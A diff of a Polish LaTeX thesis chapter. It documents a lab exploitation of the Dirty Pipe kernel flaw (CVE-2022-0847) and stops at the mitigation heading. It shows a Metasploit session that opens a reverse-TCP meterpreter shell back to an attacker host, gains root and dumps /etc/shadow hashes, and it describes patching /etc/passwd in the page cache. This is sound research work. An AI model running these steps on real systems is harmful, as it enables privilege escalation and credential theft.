+    3 & \mbox{\code{open(O_RDONLY)}} +\newline \mbox{\code{splice(1 B)}} (\mbox{\code{off = 4}}) & Strona 0 pliku \mbox{\code{/etc/passwd}} & \mbox{\code{CAN_MERGE = 1}} (błąd \mbox{\code{iov_iter.c}}) & Podpięcie strony \textit{Page Cache} (bajt \mbox{\code{0x04 = ':'}}) bez wyzerowania \mbox{\code{buf->flags}} \\
+    4 & Zapis do potoku (\mbox{\code{write(2)}}) & Ta sama strona \mbox{\code{/etc/passwd}} & \mbox{\code{CAN_MERGE = 1}} & Nadpisanie od \mbox{\code{off = 5}}: \mbox{\code{root:x:0:0:...}} przechodzi w \mbox{\code{root::0:0:...}} (\mbox{\code{i_size}} bez zmian, \mbox{\code{PG_dirty = 0}}) \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
+
+\section{Przebieg eksploatacji i eskalacja uprawnień}\label{sec:cs4-eksploatacja}
+
+\lead{Weryfikacja warunków brzegowych dla zasobów na \texttt{cs4lab}}
+Z poziomu konta \code{cs4user} (\code{UID 1001}) sprawdzono metadane i-node, odmowę dostępu VFS dla \code{/etc/shadow} oraz układ bajtów plików \code{/etc/passwd} i \code{/bin/passwd} (Listing \ref{lst:cs4-target-inspection}). Śledzenie wywołań systemowych narzędziem \code{strace} potwierdziło natychmiastowe odrzucenie \code{openat(AT_FDCWD, "/etc/shadow", O_RDONLY)} kodem \code{-1 EACCES}. Zrzut szesnastkowy \code{/etc/passwd} wskazał bajt \code{0x78} (\code{x}) na przesunięciu \code{0x05}, natomiast nagłówek ELF binarki \code{/bin/passwd} (59\,976 B) ujawnił cztery segmenty \code{LOAD} (w tym dwa pierwsze od \code{0x0000} i \code{0x3000}) oraz punkt wejścia \code{0x59b0}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Inspekcja metadanych DAC, odmowy VFS (\texttt{EACCES}) dla \texttt{/etc/shadow} oraz przesunięć bajtowych w \texttt{/etc/passwd} i \texttt{/usr/bin/chsh} na koncie \texttt{cs4user}}, label={lst:cs4-target-inspection}]
-cs4user@cs4lab:~$ stat -c '%n | mode=%a (%A) | owner=%U:%G | inode=%i | size=%s' /etc/shadow /etc/passwd /usr/bin/chsh
-/etc/shadow | mode=640 (-rw-r-----) | owner=root:shadow | inode=394804 | size=1227
-/etc/passwd | mode=644 (-rw-r--r--) | owner=root:root | inode=394808 | size=1875
-/usr/bin/chsh | mode=4755 (-rwsr-xr-x) | owner=root:root | inode=572 | size=44808
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Inspekcja metadanych DAC, odmowy VFS (\texttt{EACCES}) dla \texttt{/etc/shadow} oraz struktury \texttt{/etc/passwd} i \texttt{/bin/passwd}}, label={lst:cs4-target-inspection}]
+cs4user@cs4lab:~$ stat -c '%n | mode=%a (%A) | owner=%U:%G | inode=%i | size=%s' /etc/shadow /etc/passwd /bin/passwd
+/etc/shadow | mode=640 (-rw-r-----) | owner=root:shadow | inode=2195 | size=1164
+/etc/passwd | mode=644 (-rw-r--r--) | owner=root:root | inode=74340 | size=1812
+/bin/passwd | mode=4755 (-rwsr-xr-x) | owner=root:root | inode=1725 | size=59976
 cs4user@cs4lab:~$ strace -e trace=openat cat /etc/shadow
 openat(AT_FDCWD, "/etc/ld.so.cache", O_RDONLY|O_CLOEXEC) = 3
 openat(AT_FDCWD, "/lib/x86_64-linux-gnu/libc.so.6", O_RDONLY|O_CLOEXEC) = 3
-openat(AT_FDCWD, "/usr/lib/locale/locale-archive", O_RDONLY|O_CLOEXEC) = 3
-openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = -1 EACCES (Permission denied)
 [...]
+openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = -1 EACCES (Permission denied)
 cat: /etc/shadow: Permission denied
 +++ exited with 1 +++
 cs4user@cs4lab:~$ head -n 1 /etc/passwd | xxd -g 1
 00000000: 72 6f 6f 74 3a 78 3a 30 3a 30 3a 72 6f 6f 74 3a  root:x:0:0:root:
 00000010: 2f 72 6f 6f 74 3a 2f 62 69 6e 2f 62 61 73 68 0a  /root:/bin/bash.
-cs4user@cs4lab:~$ readelf -h -l /usr/bin/chsh | grep -E 'Magic:|Entry point|LOAD'
-  Magic:   7f 45 4c 46 02 01 01 00 00 00 00 00 00 00 00 00
-  Entry point address:               0x58e0
+cs4user@cs4lab:~$ readelf -h -l /bin/passwd | grep -E 'Magic:|Entry point|LOAD'
+  Magic:   7f 45 4c 46 02 01 01 00 00 00 00 00 00 00 00 00 
+  Entry point address:               0x59b0
   LOAD           0x0000000000000000 0x0000000000000000 0x0000000000000000
   LOAD           0x0000000000003000 0x0000000000003000 0x0000000000003000
-  LOAD           0x0000000000008000 0x0000000000008000 0x0000000000008000
-  LOAD           0x00000000000099f0 0x000000000000a9f0 0x000000000000a9f0
+  LOAD           0x000000000000a000 0x000000000000a000 0x000000000000a000
+  LOAD           0x000000000000c9d0 0x000000000000d9d0 0x000000000000d9d0
 \end{lstlisting}
 \end{minipage}
 
-Zestawienie właściwości kluczowych zasobów systemowych względem warunków brzegowych błędu \code{CVE-2022-0847} przedstawiono w Tabeli \ref{tab:cs4-cele-zasoby}, natomiast w Tabeli \ref{tab:cs4-stany-bufora} zilustrowano krok po kroku ewolucję pól struktury \code{struct pipe_buffer} oraz zawartości pierwszej linii \code{/etc/passwd} w pamięci \textit{Page Cache} w trakcie hipotetycznego przebiegu Wariantu A (bez naruszania rozmiaru \code{i_size = 1875} B i bez modyfikacji bajtu zerowego).
+\lead{Weryfikacja prymitywu zapisu w Page Cache programem diagnostycznym}
+W celu deterministycznego potwierdzenia prymitywu nadpisania pamięci podręcznej bez modyfikowania krytycznych plików systemowych utworzono dedykowany plik testowy \code{/var/tmp/ro_audit_target} (\code{0444 root:root}, zsynchronizowany na dysku przed testem) z treścią kontrolną \code{ORIGINAL_DISK_RECORD_READONLY_0444}. Z konta \code{cs4user} skompilowano program \code{pagecache_pipe_audit.c} (pełny kod w Załączniku \ref{app:cs4-kod}, Listing \ref{lst:cs4-audit-code}) i uruchomiono go na jądrze \code{5.15.20} (Listing \ref{lst:cs4-cache-audit}). Program otworzył plik w trybie \mbox{\code{O_RDONLY}}, przeniósł 1 bajt przez \code{splice(2)} i zapisał do potoku ciąg \code{DIRTYPIPE_PAGECACHE_TEST}. Odczyt po wykonaniu wykazał zmianę treści na \code{ODIRTYPIPE_PAGECACHE_TESTONLY_0444} przy nienaruszonym bajcie zerowym (\code{O}). Po wymuszeniu opróżnienia buforów poleceniem \code{sudo sysctl vm.drop_caches=3} plik samoczynnie powrócił do pierwotnej treści z dysku, co dowodzi braku zapalenia bitu \code{PG_dirty}.
 
-\begin{table}[H]
-  \centering
-  \caption{Sekwencja zmian pól struktury \texttt{struct pipe\_buffer} i bufora \textit{Page Cache} dla pierwszego wiersza \texttt{/etc/passwd} (Wariant A)}\label{tab:cs4-stany-bufora}
-  \tablefont
-  \begin{tabularx}{\linewidth}{c L{2.5cm} L{2.6cm} L{2.3cm} Y}
-    \toprule
-    \hcell{Krok} & \hcell{Operacja systemowa} & \hcell{Wskaźnik \mbox{\code{buf->page}}} & \hcell{Pole \mbox{\code{buf->flags}}} & \hcell{Stan bufora i efekt w pamięci RAM} \\
-    \midrule
-    1 & Wypełnienie potoku (\mbox{\code{write(2)}}) & Strony anonimowe potoku & \mbox{\code{CAN\_MERGE = 1}} & Alokacja wszystkich 16 slotów pierścienia potoku i zapalenie bitu scalania w każdym wpisie \\
-    2 & Opróżnienie potoku (\mbox{\code{read(2)}}) & Zwolniony slot (\mbox{\code{len = 0}}) & \mbox{\code{CAN\_MERGE = 1}} (pozostałość) & Dane odczytane, lecz pole \mbox{\code{flags}} w zwolnionej strukturze nie zostaje wyzerowane \\
-    3 & \mbox{\code{open(O\_RDONLY)}} +\newline \mbox{\code{splice(1 B)}} przy \mbox{\code{off = 4}} & Strona 0 pliku \mbox{\code{/etc/passwd}} & \mbox{\code{CAN\_MERGE = 1}} (błąd \mbox{\code{iov\_iter.c}}) & Podpięcie strony \textit{Page Cache} (bajt \mbox{\code{0x04 = ':'}}) bez wyzerowania \mbox{\code{buf->flags}} \\
-    4 & Zapis do potoku (\mbox{\code{write(2)}}) & Ta sama strona \mbox{\code{/etc/passwd}} & \mbox{\code{CAN\_MERGE = 1}} & Dopisanie od \mbox{\code{off = 5}}: \mbox{\code{root:x:0:0:root:...}} przechodzi w \mbox{\code{root::0:0:root :...}} (\mbox{\code{i\_size}} bez zmian, \mbox{\code{PG\_dirty = 0}}) \\
-    5 & Odczyt przez PAM (\mbox{\code{su}} / \mbox{\code{login}}) & Wspólny \textit{Page Cache} & Nie dotyczy & Moduł \mbox{\code{pam\_unix}} odczytuje puste pole hasła dla \mbox{\code{root}} i pomija weryfikację w \mbox{\code{/etc/shadow}} \\
-    \bottomrule
-  \end{tabularx}
-\end{table}
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Test nadpisania strony \textit{Page Cache} pliku \texttt{0444} oraz dowód ulotności (\texttt{PG\_dirty = 0}) na jądrze \texttt{5.15.20}}, label={lst:cs4-cache-audit}]
+cs4user@cs4lab:~$ ls -l /var/tmp/ro_audit_target
+-r--r--r-- 1 root root 35 Dec  8 22:04 /var/tmp/ro_audit_target
+cs4user@cs4lab:~$ gcc -Wall -Wextra -O2 -o pagecache_pipe_audit pagecache_pipe_audit.c -lseccomp
+cs4user@cs4lab:~$ ./pagecache_pipe_audit
+[*] Page Cache Audit (uid=1001, seccomp=off)
+[+] Before : "ORIGINAL_DISK_RECORD_READONLY_0444"
+[+] After  : "ODIRTYPIPE_PAGECACHE_TESTONLY_0444"
+cs4user@cs4lab:~$ cat /var/tmp/ro_audit_target
+ODIRTYPIPE_PAGECACHE_TESTONLY_0444
+cs4admin@cs4lab:~$ sudo sysctl vm.drop_caches=3
+vm.drop_caches = 3
+cs4user@cs4lab:~$ cat /var/tmp/ro_audit_target
+ORIGINAL_DISK_RECORD_READONLY_0444
+\end{lstlisting}
+\end{minipage}
 
-\begin{table}[H]
-  \centering
-  \caption{Podatność zasobów uwierzytelniania na bezpośrednią i pośrednią manipulację w wektorze Dirty Pipe}\label{tab:cs4-cele-zasoby}
-  \tablefont
-  \begin{tabularx}{\linewidth}{L{2.8cm} L{2.4cm} L{2.4cm} Y}
-    \toprule
-    \hcell{Zasób systemowy} & \hcell{Domyślne DAC} & \hcell{Bezpośredni \mbox{\code{splice(2)}}} & \hcell{Rola w scenariuszu eskalacji do bazy haseł} \\
-    \midrule
-    \mbox{\code{/etc/shadow}} & \mbox{\code{0640}} \mbox{\code{root:shadow}} & \xmark\ Zablokowany (\mbox{\code{EACCES}}) & Brak możliwości otwarcia w trybie \mbox{\code{O\_RDONLY}} przez zwykłego użytkownika; cel osiągany wyłącznie pośrednio po uzyskaniu \mbox{\code{UID 0}} \\
-    \mbox{\code{/etc/passwd}} & \mbox{\code{0644}} \mbox{\code{root:root}} & \cmark\ Możliwy (\mbox{\code{offset >= 1}}) & Nadpisanie pola znacznika \code{x} lub identyfikatora \code{UID} w \textit{Page Cache} wyłącza odpytywanie \mbox{\code{/etc/shadow}} przez stos PAM \\
-    Programy \mbox{\code{SUID}}\newline (np. \mbox{\code{/usr/bin/chsh}}) & \mbox{\code{4755}} \mbox{\code{root:root}} & \cmark\ Możliwy (kod ELF) & Modyfikacja segmentu kodu w \textit{Page Cache} i wywołanie \mbox{\code{execve(2)}} przyznaje procesowi \mbox{\code{EUID = 0}} oraz pełny dostęp do \mbox{\code{/etc/shadow}} \\
-    \bottomrule
-  \end{tabularx}
-\end{table}
+\lead{Eskalacja uprawnień z konta \texttt{cs4user} do kontekstu \texttt{UID 0}}
+W kolejnym kroku przeprowadzono z maszyny Kali Linux (\mbox{\code{192.168.56.101}}) pełną eskalację za pomocą frameworka Metasploit (Listing \ref{lst:cs4-msf-escalation}). Najpierw modułem \code{ssh_login} zestawiono nieuprzywilejowaną sesję SSH (\code{SSH session 1}) dla konta \code{cs4user}, a następnie uruchomiono moduł lokalny \code{cve_2022_0847_dirtypipe} z celem \code{/bin/passwd} oraz ładunkiem zwrotnym \code{linux/x64/meterpreter/reverse_tcp}. Moduł wygenerował kod ELF (obcięty o pierwszy bajt \code{0x7f} i mieszczący się w pozostałej części pierwszej strony do 4095 B), nadpisał tymczasowo pamięć podręczną programu \code{/bin/passwd}, uruchomił go z bitem \code{SUID} i odtworzył oryginalne bajty binarki, otwierając sesję \code{Meterpreter session 2} w kontekście \code{root}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Uzyskanie sesji wstępnej SSH i eskalacja uprawnień \texttt{cs4user -> root} modułem \texttt{cve\_2022\_0847\_dirtypipe}}, label={lst:cs4-msf-escalation}]
+msf > use auxiliary/scanner/ssh/ssh_login
+msf auxiliary(scanner/ssh/ssh_login) > set RHOSTS 192.168.56.102
+RHOSTS => 192.168.56.102
+msf auxiliary(scanner/ssh/ssh_login) > set USERNAME cs4user
+USERNAME => cs4user
+msf auxiliary(scanner/ssh/ssh_login) > set PASSWORD cs4-user-pass
+PASSWORD => cs4-user-pass
+msf auxiliary(scanner/ssh/ssh_login) > run
+[+] Success: 'cs4user:cs4-user-pass' 'uid=1001(cs4user) gid=1001(cs4user) groups=1001(cs4user) Linux cs4lab 5.15.20-051520-generic #202202050734 SMP Sat Feb 5 12:38:26 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux '
+[*] SSH session 1 opened (192.168.56.101:34871 -> 192.168.56.102:22)
+msf auxiliary(scanner/ssh/ssh_login) > use exploit/linux/local/cve_2022_0847_dirtypipe
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > set SESSION 1
+SESSION => 1
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > set LHOST 192.168.56.101
+LHOST => 192.168.56.101
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > set LPORT 4444
+LPORT => 4444
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > set SUID_BINARY_PATH /bin/passwd
+SUID_BINARY_PATH => /bin/passwd
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > run -z
+[*] Started reverse TCP handler on 192.168.56.101:4444
+[*] Running automatic check ("set AutoCheck false" to disable)
+[+] The target appears to be vulnerable. Linux kernel version found: 5.15.20
+[*] Executing exploit '/tmp/.nyhfluffhdp /bin/passwd'
+[*] Sending stage (3106788 bytes) to 192.168.56.102
+[+] Deleted /tmp/.nyhfluffhdp
+[*] Meterpreter session 2 opened (192.168.56.101:4444 -> 192.168.56.102:33536)
+\end{lstlisting}
+\end{minipage}
 
 \section{Analiza poeksploatacyjna}\label{sec:cs4-analiza-poeksploatacyjna}
 
-\lead{Ulotność modyfikacji w Page Cache a trwałość zmian na nośniku blokowym}
-Szczególną cechą poeksploatacyjną wektora Dirty Pipe, odróżniającą go od klasycznych eskalacji w przestrzeni użytkownika oraz ucieczek z kontenera (por. Rozdział \ref{sec:cs3-analiza-poeksploatacyjna}), jest rozbieżność pomiędzy stanem pamięci operacyjnej a zawartością fizycznego systemu plików \code{ext4} na dysku \cite{kellermann-dirtypipe}:
-\begin{itemize}
-    \item \textbf{Brak zapalenia bitu \code{PG_dirty} podczas zapisu przez potok:} w prawidłowej ścieżce zapisu VFS wywołanie \code{write(2)} uruchamia operacje przestrzeni adresowej systemu plików (\code{write_begin} i \code{write_end}) oraz funkcję \code{mark_page_dirty()}, oznaczając zmodyfikowaną ramkę strony jako \enquote{brudną} (\code{PG_dirty}). Wątki robocze jądra odpowiedzialne za synchronizację (\textit{writeback}) zapisują na dysk wyłącznie strony posiadające ten znacznik. W przypadku błędu \code{CVE-2022-0847} funkcja \code{pipe_write()} kopiuje dane bezpośrednio pod adres fizyczny strony, nie informując warstwy VFS ani sterownika \code{ext4} o dokonanej zmianie.
-    \item \textbf{Natychmiastowa widoczność systemowa przy braku śladu dyskowego:} ponieważ wszystkie procesy w systemie (w tym demony \code{sshd}, \code{login}, \code{su} oraz podsystem \code{execve}) korzystają ze wspólnego bufora \textit{Page Cache}, zmodyfikowana zawartość \code{/etc/passwd} lub programu \code{SUID} staje się natychmiast aktywna w całym systemie gospodarza, mimo że bloki na dysku oraz sumy kontrolne odczytywane bezpośrednio z urządzenia blokowego pozostają niezmienione.
-    \item \textbf{Warunki utraty lub utrwalenia modyfikacji:} jeżeli strona nie zostanie równolegle zmodyfikowana przez inny, uprawniony proces systemowy, pozostaje w oczach jądra stroną \enquote{czystą}. Zwolnienie pamięci podręcznej pod wpływem presji pamięciowej RAM, wymuszone opróżnienie buforów (\code{sysctl vm.drop_caches=3}) lub restart maszyny powoduje porzucenie zmodyfikowanej strony i samoczynny powrót pliku do oryginalnej postaci z dysku. Zachowanie to zweryfikowano na maszynie \code{cs4lab} za pomocą narzędzia \code{fincore} badającego rezydentność stron w \textit{Page Cache} (Listing \ref{lst:cs4-pagecache-shadow}): przed opróżnieniem buforów program \code{/usr/bin/chsh} zajmował w RAM wszystkie 11 stron (\code{44K}), natomiast bezpośrednio po wywołaniu \code{vm.drop_caches=3} jego reprezentacja w pamięci podręcznej spadła do \code{0B} (0 stron). Warto przy tym zauważyć interesujący szczegół diagnostyczny: pliki \code{/etc/passwd} oraz \code{/etc/shadow} w tym samym odczycie ponownie wykazały po 1 rezydentnej stronie (\code{4K}), ponieważ samo uruchomienie kolejnego polecenia przez \code{sudo} wywołało moduł uwierzytelniania PAM, który natychmiast wczytał oba pliki z powrotem do \textit{Page Cache}. Z perspektywy bezpieczeństwa ulotność czystych stron nie ogranicza jednak skutków ataku: po uzyskaniu powłoki z identyfikatorem \code{UID 0} każde kolejne działanie w tym kontekście (np. standardowy zapis do \code{/etc/shadow}) przechodzi już przez pełną ścieżkę VFS z ustawieniem \code{PG_dirty} i trwałym zapisem w dzienniku \code{ext4}.
-\end{itemize}
+\lead{Przejęcie kontekstu \texttt{UID 0}, odczyt \texttt{/etc/shadow} i weryfikacja funkcji skrótu}
+Z poziomu uzyskanej sesji \code{Meterpreter session 2} zweryfikowano identyfikator użytkownika (\code{getuid -> root}), maski uprawnień procesu w \code{/proc/self/status} oraz odczytano chronione rekordy z pliku \code{/etc/shadow} (Listing \ref{lst:cs4-postexploit}). Polecenie \code{id} potwierdziło przejęcie kontekstu \code{uid=0(root)} (przy zachowaniu \code{gid=1001(cs4user)} odziedziczonego z powłoki wywołującej), a maski \code{CapPrm}, \code{CapEff} i \code{CapBnd} przyjęły pełną wartość \code{000001ffffffffff}, zawierającą m.in. \code{CAP_DAC_OVERRIDE} oraz \code{CAP_DAC_READ_SEARCH}. Aktywne w Ubuntu domyślne profile AppArmor (37 profili w trybie \textit{enforce}) nie obejmują nieprofilowanej powłoki administratora (\textit{unconfined}), dlatego nie zablokowały eksfiltracji skrótów z \code{/etc/shadow} \cite{kernel-lsm}.
+
+Wszystkie trzy rekordy kont (\code{root}, \code{cs4admin}, \code{cs4user}) wykorzystują funkcję skrótu \code{yescrypt} (\code{$y$j9T$}) z unikalną solą kryptograficzną \cite{libxcrypt-crypt}. Zastosowanie funkcji pamięciowo-trudnej znacząco podnosi koszt ataków słownikowych offline na akceleratorach GPU w porównaniu ze starszym algorytmem \code{SHA-512-crypt} (\code{$6$}). Poprawność wykradzionych parametrów potwierdzono narzędziem \code{mkpasswd -m yescrypt} dla haseł laboratoryjnych kont \code{root} (sól \code{FLoASt.hgr9NodqQxoivE/}) oraz \code{cs4user} (sól \code{CS6MZVceyrPTqV5QM2RM6/}), uzyskując skróty identyczne co do znaku (Listing \ref{lst:cs4-postexploit}). Ponieważ proces uzyskał pełne \code{UID 0}, zagrożona jest także integralność systemu plików - zapis do \code{/etc/shadow} z tej sesji przechodzi już przez standardową ścieżkę VFS z zapaleniem \code{PG_dirty} i trwałym zapisem na nośniku \code{ext4}.
 
 \noindent\begin{minipage}{\linewidth}
-\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja rezydentności stron w \textit{Page Cache} (\texttt{fincore}, \texttt{vm.drop\_caches=3}) oraz struktury rekordów \texttt{/etc/shadow} na maszynie \texttt{cs4lab}}, label={lst:cs4-pagecache-shadow}]
-cs4admin@cs4lab:~$ cat /etc/passwd > /dev/null && /usr/bin/chsh --version > /dev/null 2>&1
-cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /usr/bin/chsh
-  RES PAGES  SIZE FILE
-   4K     1  1.8K /etc/passwd
-   4K     1  1.2K /etc/shadow
-  44K    11 43.8K /usr/bin/chsh
-cs4admin@cs4lab:~$ sudo sysctl vm.drop_caches=3
-vm.drop_caches = 3
-cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /usr/bin/chsh
-  RES PAGES  SIZE FILE
-   4K     1  1.8K /etc/passwd
-   4K     1  1.2K /etc/shadow
-   0B     0 43.8K /usr/bin/chsh
-cs4admin@cs4lab:~$ sudo grep -E '^(root|cs4admin|cs4user):' /etc/shadow
-root:$y$j9T$EqBJXS6fn/RruOAAzN5zi0$EPpodG9EDuwy.cFZpsqzf40VWwJFgacg0bt0EMtmSj7:20794:0:99999:7:::
-cs4admin:$6$1KmTYmYOgkm7lPq4$L6V4GJi2wS6dmCeCJ138RRpNr0.gY0aPIBu8WQIIar04NzDcdoQSGJ8Bz1MrDIOKchiO7ifr8qyhYy85ejJcR1:20794:0:99999:7:::
-cs4user:$y$j9T$MTPsLXTHxQ5T3OzcWWwfd0$.pzuwoY0t7qy2kxEn71bc25AWVR9bMb8F1CS06aD7h2:20794:0:99999:7:::
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja kontekstu \texttt{UID 0}, odczyt \texttt{/etc/shadow} oraz weryfikacja parametrów \texttt{yescrypt} narzędziem \texttt{mkpasswd}}, label={lst:cs4-postexploit}]
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > sessions -i 2 -C "getuid"
+[*] Running 'getuid' on meterpreter session 2 (192.168.56.102)
+Server username: root
+msf exploit(linux/local/cve_2022_0847_dirtypipe) > sessions -i 2 -c "id; grep Cap /proc/self/status; grep -E '^(root|cs4admin|cs4user):' /etc/shadow"
+uid=0(root) gid=1001(cs4user) groups=1001(cs4user)
+CapInh:	0000000000000000
+CapPrm:	000001ffffffffff
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+CapAmb:	0000000000000000
+root:$y$j9T$FLoASt.hgr9NodqQxoivE/$1Q33fD21wPm0xHtd5W0MmIeGGbH43WF/BT3X68t/RS4:20795:0:99999:7:::
+cs4admin:$y$j9T$c7xGrmlzref/zneMAL79d.$dpLx0F8W4ra3S9kx6VNwnXjsOz8BSZs5/SEM4o4RiK9:20795:0:99999:7:::
+cs4user:$y$j9T$CS6MZVceyrPTqV5QM2RM6/$wCgdYVKieUrQ166Yo2R.qwlRwzdFFDG3TaisWGl1x.1:20795:0:99999:7:::
+
+cs4admin@cs4lab:~$ mkpasswd -m yescrypt -S '$y$j9T$FLoASt.hgr9NodqQxoivE/' cs4-root-pass
+$y$j9T$FLoASt.hgr9NodqQxoivE/$1Q33fD21wPm0xHtd5W0MmIeGGbH43WF/BT3X68t/RS4
+cs4admin@cs4lab:~$ mkpasswd -m yescrypt -S '$y$j9T$CS6MZVceyrPTqV5QM2RM6/' cs4-user-pass
+$y$j9T$CS6MZVceyrPTqV5QM2RM6/$wCgdYVKieUrQ166Yo2R.qwlRwzdFFDG3TaisWGl1x.1
 \end{lstlisting}
 \end{minipage}
 
-\lead{Konsekwencje dla poufności i integralności systemowej bazy haseł}
-Przełamanie granicy \textit{Ring 3 / Ring 0} za pośrednictwem podsystemu \textit{Page Cache} uderza w oba filary ochrony bazy poświadczeń opisane w Rozdziale \ref{ch:podstawy-teoretyczne}:
-\begin{enumerate}
-    \item \textbf{Zależność ochrony \code{/etc/shadow} od integralności \code{/etc/passwd}:} analiza Wariantu A dowodzi, że sama restrykcyjna kontrola dostępu do \code{/etc/shadow} (\code{0640 root:shadow}) nie wystarcza do ochrony konta \code{root}, jeżeli naruszona zostanie integralność publicznie czytelnego pliku \code{/etc/passwd}. Usunięcie odwołania \code{x} w pamięci podręcznej całkowicie wyłącza mechanizm weryfikacji kryptograficznej w PAM, pozwalając na uwierzytelnienie bez znajomości hasła i bez bezpośredniego dotykania pliku \code{/etc/shadow}.
-    \item \textbf{Pełna kompromitacja po przejęciu kontekstu administracyjnego (\code{UID 0}):} niezależnie od tego, czy eskalacja nastąpiła przez modyfikację \code{/etc/passwd}, czy przez przejęcie programu \code{SUID root} (Wariant B), proces uzyskujący w jądrze strukturę poświadczeń \code{struct cred} z \code{UID = EUID = FSUID = 0} oraz pełnym zestawem capabilities (\code{CAP_DAC_OVERRIDE}, \code{CAP_DAC_READ_SEARCH}) dysponuje nieograniczonym prawem odczytu i zapisu pliku \code{/etc/shadow}. Jak pokazuje zrzut bazy \code{/etc/shadow} z maszyny \code{cs4lab} (Listing \ref{lst:cs4-pagecache-shadow}), ujawnieniu ulegają wówczas dwa typy skrótów: konta \code{root} (sól \code{EqBJXS6fn/RruOAAzN5zi0}) oraz \code{cs4user} (sól \code{MTPsLXTHxQ5T3OzcWWwfd0}) chronione są pamięciożerną funkcją \code{yescrypt} (\code{$y$j9T$}) \cite{libxcrypt-crypt}, natomiast główne konto instalacyjne \code{cs4admin} (należące do grupy \code{sudo}) przechowuje skrót \code{SHA-512-crypt} (\code{$6$}, sól \code{1KmTYmYOgkm7lPq4}), znacznie bardziej podatny na akcelerowane na kartach GPU ataki słownikowe offline. Aktywne w środowisku domyślne profile \code{AppArmor} w Ubuntu chronią wybrane usługi sieciowe, lecz nie ograniczają nieprofilowanej powłoki administratora (\textit{unconfined}), przez co po osiągnięciu \code{UID 0} nie blokują ani eksfiltracji, ani trwałej podmiany rekordów w bazie haseł \cite{kernel-lsm}.
-\end{enumerate}
+\lead{Ulotność modyfikacji w Page Cache a trwałość śladów na dysku}
+Porównanie wektora Dirty Pipe z ucieczką z kontenera (Sekcja \ref{sec:cs3-analiza-poeksploatacyjna}) wskazuje na istotną różnicę poeksploatacyjną na poziomie pamięci podręcznej. W standardowej ścieżce zapisu VFS wywołanie \code{write(2)} uruchamia funkcję \code{mark_page_dirty()}, ustawiając na zmodyfikowanej stronie flagę \code{PG_dirty}, co zleca wątkom jądra synchronizację z nośnikiem \code{ext4}. W przypadku \code{CVE-2022-0847} funkcja \code{pipe_write()} omija ścieżkę zapisu VFS i nie ustawia bitu \code{PG_dirty} \cite{kellermann-dirtypipe}. Dopóki inny uprawniony proces nie zapisze tej samej strony, modyfikacja jest natychmiast widoczna w całym systemie poprzez wspólny \textit{Page Cache}, lecz nie zostawia śladu w blokach na dysku i znika po restarcie lub opróżnieniu buforów (co potwierdzono w Listingu \ref{lst:cs4-cache-audit}).
+
+Dodatkową weryfikację rezydentności stron wykonano narzędziem \code{fincore} dla plików \code{/etc/passwd}, \code{/etc/shadow} oraz \code{/bin/passwd} (Listing \ref{lst:cs4-pagecache-shadow}). Przed opróżnieniem pamięci podręcznej program \code{/bin/passwd} zajmował w RAM 15 stron (\code{60K}), a po wywołaniu \code{sudo sysctl vm.drop_caches=3} jego licznik spadł do \code{0B}. Pliki \code{/etc/passwd} oraz \code{/etc/shadow} w tym samym odczycie zachowały po 1 stronie (\code{4K}), ponieważ uruchomienie kolejnego polecenia przez \code{sudo} wywołało moduł PAM i natychmiast wczytało oba pliki z dysku z powrotem do \textit{Page Cache}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, basicstyle=\ttfamily\scriptsize\linespread{0.92}\selectfont, aboveskip=0.5em, belowskip=0.5em, caption={Weryfikacja rezydentności stron w \textit{Page Cache} (\texttt{fincore})}, label={lst:cs4-pagecache-shadow}]
+cs4admin@cs4lab:~$ cat /etc/passwd > /dev/null && /bin/passwd --help > /dev/null 2>&1
+cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /bin/passwd
+  RES PAGES  SIZE FILE
+   4K     1  1.8K /etc/passwd
+   4K     1  1.1K /etc/shadow
+  60K    15 58.6K /bin/passwd
+cs4admin@cs4lab:~$ sudo sysctl vm.drop_caches=3
+vm.drop_caches = 3
+cs4admin@cs4lab:~$ sudo fincore /etc/passwd /etc/shadow /bin/passwd
+RES PAGES SIZE FILE
+ 4K     1  1.8K /etc/passwd
+ 4K     1  1.1K /etc/shadow
+ 0B     0 58.6K /bin/passwd
+\end{lstlisting}
+\end{minipage}
 
 \section{Mitygacja podatności i weryfikacja zabezpieczeń}\label{sec:cs4-mitygacja}
 
-\lead{Poprawka źródłowa w podsystemie potoków jądra Linux}
